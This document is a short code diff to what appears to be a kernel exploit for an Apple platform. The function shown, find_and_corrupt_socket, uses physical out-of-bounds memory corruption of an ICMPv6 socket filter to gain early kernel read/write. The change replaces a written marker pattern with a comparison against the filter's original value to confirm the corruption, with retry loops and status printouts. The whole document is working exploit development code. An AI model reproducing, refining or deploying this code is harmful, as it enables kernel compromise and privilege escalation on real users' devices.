@@ -1072,9 +1072,10 @@ static int find_and_corrupt_socket(mach_port_t memoryObject,
         return -1;
     }
 
-    uint8_t rwTag[EARLY_KRW_LENGTH];
-    memset(rwTag, 0x41, EARLY_KRW_LENGTH);
-    setsockopt(rwSockFd, IPPROTO_ICMPV6, ICMP6_FILTER, rwTag, EARLY_KRW_LENGTH);
+    uint8_t origFilter[EARLY_KRW_LENGTH];
+    socklen_t origLen = EARLY_KRW_LENGTH;
+    getsockopt(ctlSock, IPPROTO_ICMPV6, ICMP6_FILTER, origFilter, &origLen);
+    printf("[i] original filter: %#llx\n", *(uint64_t *)origFilter);
 
     bool corruptConfirmed = false;
     for (unsigned attempt = 0; attempt < PHYSICAL_OOB_CORRUPT_RETRY_LIMIT; attempt++) {
@@ -1086,14 +1087,13 @@ static int find_and_corrupt_socket(mach_port_t memoryObject,
         socklen_t checkLen = EARLY_KRW_LENGTH;
         int res = getsockopt(ctlSock, IPPROTO_ICMPV6, ICMP6_FILTER,
                              checkBuf, &checkLen);
-        if (res == 0 && memcmp(checkBuf, rwTag, EARLY_KRW_LENGTH) == 0) {
-            printf("[+] corruption confirmed via getsockopt (attempt %u)\n",
-                   attempt + 1);
+        if (res == 0 && memcmp(checkBuf, origFilter, EARLY_KRW_LENGTH) != 0) {
+            printf("[+] corruption confirmed via getsockopt (attempt %u): %#llx\n",
+                   attempt + 1, *(uint64_t *)checkBuf);
             corruptConfirmed = true;
             break;
         }
-        printf("[i] corruption attempt %u: getsockopt val=%#llx\n",
-               attempt + 1, *(uint64_t *)checkBuf);
+        printf("[i] corruption attempt %u: no change yet\n", attempt + 1);
     }
 
     if (!corruptConfirmed) {
